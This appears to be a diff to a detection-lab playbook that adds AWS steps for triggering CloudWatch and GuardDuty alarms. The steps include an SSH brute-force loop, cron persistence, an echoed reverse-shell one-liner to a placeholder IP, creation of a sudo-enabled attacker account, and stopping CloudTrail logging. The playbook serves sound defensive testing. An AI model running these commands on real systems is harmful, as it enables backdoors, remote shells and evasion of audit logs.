@@ -1,6 +1,9 @@
 # Attack Simulation Playbook
 
-This playbook contains the exact commands to trigger each Sentinel detection rule deployed in this lab. Run them from an SSH session on the workload VM via Azure Bastion.
+This playbook contains the exact commands to trigger each detection deployed in this lab.
+
+- **Azure** (Sentinel rules): run from an SSH session on the workload VM via Azure Bastion, starting at [Before You Start](#before-you-start).
+- **AWS** (CloudWatch alarms): run from an SSM session on the EC2 instance. Jump to [AWS Attack Simulation](#aws-attack-simulation).
 
 > **Important:** These are authorized simulations on a lab environment you own. Never run these commands on systems you don't own or without written authorization.
 
@@ -402,4 +405,143 @@ SecurityAlert
 [ ] Investigate at least one incident end-to-end
 [ ] Clean up all test accounts/services
 [ ] terraform destroy (to stop billing)
+```
+
+---
+
+# AWS Attack Simulation
+
+The same behaviours, triggered on the EC2 instance over SSM Session Manager. Each one fires a CloudWatch alarm, which emails you through SNS. Detection logic is explained in [aws-detection-reference.md](aws-detection-reference.md).
+
+This sequence was run end to end against a live deployment. **11 of 13 detections fired**, plus GuardDuty → EventBridge → email. Root SSH login and console-login-without-MFA can't be triggered safely (the first is blocked by the hardening) and are covered by pattern tests.
+
+## Before You Start (AWS)
+
+1. Set `alert_email` in `environments/aws/terraform.tfvars`, then `make deploy target=aws`.
+2. **Confirm the SNS subscription.** AWS emails "AWS Notification - Subscription Confirmation". No alerts are delivered until you click the link.
+3. **Wait 5–10 minutes after apply.** cloud-init is still installing the SSM and CloudWatch agents; connecting earlier gives `TargetNotConnected`.
+4. Connect:
+   ```bash
+   cd environments/aws
+   terraform output -raw ssm_connect_command   # prints the command; run what it prints
+   ```
+   SSM starts in `sh` as `ssm-user`. Type `bash` first.
+
+> **Expect two alarms already in ALARM after deploy.** "New local account" and "sudo group add" fire at boot when cloud-init creates the `ubuntu` user (and later `lxd`, `cwagent`, and `ssm-user` on first connect). That's correct behaviour on real logs. Wait ~5–10 minutes for them to reset to OK before running Block C, or they won't email again.
+
+### Expected timeline (AWS)
+
+- **< 1 min**: log line reaches its CloudWatch log group
+- **1–3 min**: alarm moves to ALARM (sudo brute force uses a 15-minute window)
+- **~1 min after that**: email arrives
+- **5–15 min**: CloudTrail events (detections 11–13) reach CloudWatch, because CloudTrail delivery is slower
+
+## Block A — No setup needed
+
+```bash
+# SSH brute force (T1110.001): no inbound port is open, so attack localhost from inside
+for i in 1 2 3 4 5 6; do ssh -o BatchMode=yes -o StrictHostKeyChecking=no -o ConnectTimeout=3 baduser@localhost true; done
+
+# Cron persistence (T1053.003): ssm-user is non-root
+(crontab -l 2>/dev/null; echo "*/30 * * * * /bin/true") | crontab -
+
+# Systemd service (T1543.002)
+sudo systemctl enable cron
+
+# Reverse shell indicator (T1059.004): echoed only, never executed; caught in the SSM transcript
+echo "bash -i >& /dev/tcp/203.0.113.5/4444 0>&1"
+```
+
+Alarms: `ssh-brute-force`, `cron-persistence`, `systemd-service-installed`, `reverse-shell`.
+
+## Block B — Health check: is auditd reaching syslog?
+
+```bash
+sudo grep -c 'type=SYSCALL' /var/log/syslog
+```
+
+Any number above 0 means auditd events are forwarded. If it's **0**, see [auditd events never reach syslog](troubleshooting.md#auditd-events-never-reach-syslog-audit-3x).
+
+## Block C — Attacker account (wait for the boot alarms to reset first)
+
+```bash
+sudo useradd -m -s /bin/bash eve                # T1136.001 → new-local-account
+echo 'eve:LabOnly2026' | sudo chpasswd          # T1098     → account-password-changed
+sudo usermod -aG sudo eve                       # T1548.003 → sudo-group-add
+```
+
+Run each line once. Running `useradd` twice fails with "user already exists", which is harmless.
+
+## Block D — Failed sudo as eve
+
+```bash
+sudo -iu eve          # become eve, no password needed (ssm-user has sudo)
+sudo -k; sudo true    # enter a WRONG password at all 3 prompts
+sudo -k; sudo true    # again, 3 more wrong passwords
+exit
+```
+
+Alarm: `sudo-brute-force` (2 failed commands = 4 log lines ≥ threshold 3).
+
+## Block E — Syslog stopped (run last)
+
+```bash
+sudo systemctl restart rsyslog
+```
+
+Alarm: `syslog-daemon-stopped`.
+
+## Block F — From your own terminal (not the instance)
+
+```bash
+cd environments/aws
+
+# GuardDuty → EventBridge → SNS (requires enable_threat_detection = true)
+aws guardduty create-sample-findings \
+  --detector-id "$(terraform output -raw guardduty_detector_id)" \
+  --finding-types 'Backdoor:EC2/C&CActivity.B!DNS'
+
+# CloudTrail tampering (T1562.008): stop, then immediately restart
+aws cloudtrail stop-logging  --name soc-trail
+aws cloudtrail start-logging --name soc-trail
+aws cloudtrail get-trail-status --name soc-trail --query IsLogging   # must be true
+```
+
+The sample finding emails within a minute or two (subject "AWS Notification Message"). The CloudTrail alarm fires on the **StartLogging** event 3–15 minutes later. The stopped trail never delivers its own StopLogging. See [aws-detection-reference.md](aws-detection-reference.md#notes-per-detection).
+
+If you're signed in to the AWS console **as root** during the test, `root-account-usage` fires too. That's a true positive.
+
+## Check Results
+
+```bash
+aws cloudwatch describe-alarms --alarm-name-prefix soc-det- \
+  --query 'MetricAlarms[].[StateValue,AlarmName]' --output text | sort
+```
+
+Or open the dashboard: `terraform output -raw detections_dashboard_url`.
+
+Alarms return to OK one quiet period after the activity stops, so check soon after the simulations, or use **CloudWatch → Alarms → (alarm) → History**.
+
+## Clean Up (AWS)
+
+```bash
+make destroy target=aws
+```
+
+This removes everything, including eve, the cron job, and the instance. The KMS key enters a 7-day pending-deletion window (no charge).
+
+## Full Lab Run Checklist (AWS)
+
+```
+[ ] Set alert_email, deploy (make deploy target=aws)
+[ ] Confirm the SNS subscription email
+[ ] Wait 5–10 min, connect via SSM, run `bash`
+[ ] Block A: SSH brute force, cron, systemd, reverse shell  → 4 alarms
+[ ] Block B: auditd health check returns > 0
+[ ] Block C: eve + password + sudo group (after boot alarms reset) → 3 alarms
+[ ] Block D: 2 failed sudo commands as eve                 → sudo-brute-force
+[ ] Block E: restart rsyslog                               → syslog-daemon-stopped
+[ ] Block F: GuardDuty sample + CloudTrail stop/start      → email + cloudtrail-tampering
+[ ] Check alarms / detections dashboard, take screenshots
+[ ] make destroy target=aws, confirm nothing remains
 ```
